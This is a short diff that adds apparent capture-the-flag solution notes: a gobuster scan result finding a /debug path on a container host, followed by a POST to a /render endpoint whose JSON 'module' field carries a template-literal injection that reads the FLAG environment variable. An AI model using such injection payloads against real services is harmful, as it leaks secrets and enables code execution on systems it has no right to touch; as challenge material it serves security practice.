@@ -1,0 +1,4 @@
+gobuster: http://drawreindeer.norwayeast.azurecontainer.io:3000/debug
+
+POST http://drawreindeer.norwayeast.azurecontainer.io:3000/render
+{"module":"{script: `${process.env.FLAG} 5`}"}
